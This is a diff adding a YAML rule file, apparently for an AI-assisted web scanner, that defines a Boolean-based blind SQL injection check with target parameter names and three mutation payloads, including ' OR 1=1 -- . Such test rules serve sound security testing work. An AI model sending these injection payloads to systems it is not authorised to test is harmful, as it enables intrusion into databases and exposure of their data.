@@ -1,0 +1,34 @@
+id: sqli_boolean_blind
+name: Boolean-Based Blind SQL Injection
+category: SQLI
+description: Injects SQL conditional expressions (tautologies and contradictions) to infer database logic via differential response state.
+wstg_id: WSTG-INPV-05
+portswigger_category: sql-injection
+severity: CRITICAL
+triggers:
+  param_names:
+    - id
+    - category
+    - search
+    - q
+    - query
+    - filter
+    - sort
+    - order
+    - user
+    - username
+    - account
+  param_locations:
+    - query
+    - form_body
+    - json_body
+mutations:
+  - label: quote_probe
+    value: "'"
+  - label: boolean_true
+    value: "' OR 1=1 -- "
+  - label: boolean_false
+    value: "' AND 1=2 -- "
+rag_query: sql injection boolean blind union select
+invariant_type: boolean_differential
+repeater_tab_prefix: AI-SQLI
